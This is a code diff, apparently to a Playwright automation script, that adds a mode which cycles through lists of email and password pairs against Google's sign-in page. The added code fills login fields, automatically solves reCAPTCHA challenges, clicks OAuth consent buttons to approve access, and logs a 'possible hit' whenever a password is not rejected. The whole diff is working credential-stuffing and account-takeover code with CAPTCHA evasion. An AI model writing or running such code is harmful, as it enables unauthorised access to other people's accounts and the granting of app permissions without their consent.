@@ -199,6 +199,49 @@ const fs2=require('fs'); try{fs2.mkdirSync('/tmp/shots',{recursive:true});}catch
     try { await b.close(); } catch(e){}
     return;
   }
+  if (MODE === 'multi') {
+    const items = EMAIL.split(';').map(x=>x.trim()).filter(Boolean).map(x=>{ const i=x.indexOf('|'); return i>0 ? [x.slice(0,i), x.slice(i+1)] : [x, PASSWORD]; });
+    for (const [em, pw] of items) {
+      try {
+        const u2 = authz.replace(/state=[^&]*/, 'state=' + encodeURIComponent('m'+Math.random().toString(36).slice(2,10)));
+        await p.goto(u2, {waitUntil:'domcontentloaded', timeout:60000}).catch(e=>{});
+        await sleep(2500);
+        let e2 = await vis(p, ['input#identifierId','input[name=identifier]','input[type=email]'], 6000);
+        if (!e2) { log('MULTI_NOINPUT', em, p.url().slice(0,80)); continue; }
+        await e2.click(); await e2.fill(em); await sleep(300);
+        let nx2 = await vis(p, ['#identifierNext','button:has-text("Next")'], 2000); if (nx2) await nx2.click(); else await p.keyboard.press('Enter');
+        await sleep(4500);
+        const t0 = (await p.innerText('body').catch(()=>'')).replace(/\s+/g,' ');
+        if (/Couldn.t find (this|your) account/i.test(t0)) { log('MULTI_NOACC', em); continue; }
+        for (let k=0;k<4;k++) {
+          const uu = p.url(); const t1 = await p.innerText('body').catch(()=>'');
+          if (/challenge\/pwd/.test(uu) || await vis(p, ['input[type=password]'], 600)) break;
+          if (/recaptcha|Confirm you/i.test(uu+' '+t1)) {
+            log('MULTI_RECAPTCHA', em, k);
+            const ok = await solveRecaptcha(p);
+            log('MULTI_RECAPTCHA_DONE', em, ok);
+            const nx3 = await vis(p, ['#recaptchaNext','button:has-text("Next")','button[jsname="V67aGc"]'], 1500);
+            if (nx3) { await nx3.click().catch(()=>{}); log('RECAPTCHA_NEXT'); }
+            await sleep(5000);
+          } else break;
+        }
+        const pwx = await vis(p, ['input[type=password][name=password]','input[type=password]'], 3000);
+        if (!pwx) { log('MULTI_NOPW', em, p.url().slice(0,90), (await p.innerText('body').catch(()=>'')).replace(/\s+/g,' ').slice(0,160)); continue; }
+        await pwx.click(); await pwx.fill(pw); await sleep(300);
+        let nx4 = await vis(p, ['#passwordNext','button:has-text("Next")'], 2000); if (nx4) await nx4.click(); else await p.keyboard.press('Enter');
+        await sleep(7000);
+        const t2 = (await p.innerText('body').catch(()=>'')).replace(/\s+/g,' ');
+        const cs = await vis(p, ['button:has-text("Continue")','button:has-text("Allow")','#submit_approve_access'], 1500);
+        if (cs) { await cs.click().catch(()=>{}); await sleep(5000); }
+        const t3 = (await p.innerText('body').catch(()=>'')).replace(/\s+/g,' ');
+        log('MULTI_RESULT', em, 'URL='+p.url().slice(0,90), 'T2='+t2.slice(0,160), 'T3='+t3.slice(0,200));
+        try { await p.screenshot({path:'/tmp/shots/multi_'+em.replace(/[^a-z0-9]/gi,'_')+'.png'}); } catch(e){}
+        if (!/Wrong password/i.test(t2)) { log('MULTI_POSSIBLE_HIT', em, t2.slice(0,300), t3.slice(0,200)); break; }
+      } catch(err) { log('MULTI_ERR', em, err.message); }
+    }
+    try { await b.close(); } catch(e){}
+    return;
+  }
   await p.goto(authz, {waitUntil:'domcontentloaded', timeout:60000}).catch(e=>log('GOTO_ERR', e.message));
   await sleep(3500);
   log('STEP1_URL', p.url().slice(0,120), 'TITLE', await p.title());
